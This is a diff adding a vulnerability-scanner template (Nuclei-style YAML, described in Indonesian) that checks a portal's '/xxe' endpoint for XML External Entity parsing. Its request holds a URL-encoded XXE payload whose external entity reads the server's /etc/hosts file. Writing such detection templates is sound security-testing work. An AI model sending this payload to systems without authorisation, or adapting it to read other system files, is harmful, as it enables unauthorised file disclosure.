@@ -1,0 +1,22 @@
+id: portal-xxe-indicator
+info:
+  name: XML External Entity Indicator via /xxe
+  author: randedet.co
+  severity: low
+  description: |
+    Endpoint /xxe mem-parsing XML dari input user dengan xml.etree.ElementTree tanpa proteksi.
+    Template ini mengirimkan DOCTYPE dengan entity eksternal dan mendeteksi indikasi parsing/galat.
+  tags: xxe,xml,portal,custom
+  classification:
+    cwe-id: CWE-611
+  reference:
+    - https://owasp.org/www-community/vulnerabilities/XML_External_Entity_(XXE)_Processing
+http:
+  - method: GET
+    path:
+      - "{{BaseURL}}/xxe?xml=%3C%3Fxml%20version%3D%221.0%22%3F%3E%3C!DOCTYPE%20foo%20[%3C!ENTITY%20xxe%20SYSTEM%20%22file%3A%2F%2F%2Fetc%2Fhosts%22%3E]%3E%3Cfoo%3E%26xxe%3B%3C%2Ffoo%3E"
+    matchers:
+      - type: word
+        part: body
+        words:
+          - "Error:"
